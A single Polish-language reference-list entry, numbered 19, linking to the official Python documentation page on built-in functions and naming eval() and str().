 - [19] [Dokumentacja Pythona - funkcje wbudowane: `eval()` i `str()`](https://docs.python.org/3/library/functions.html)
 
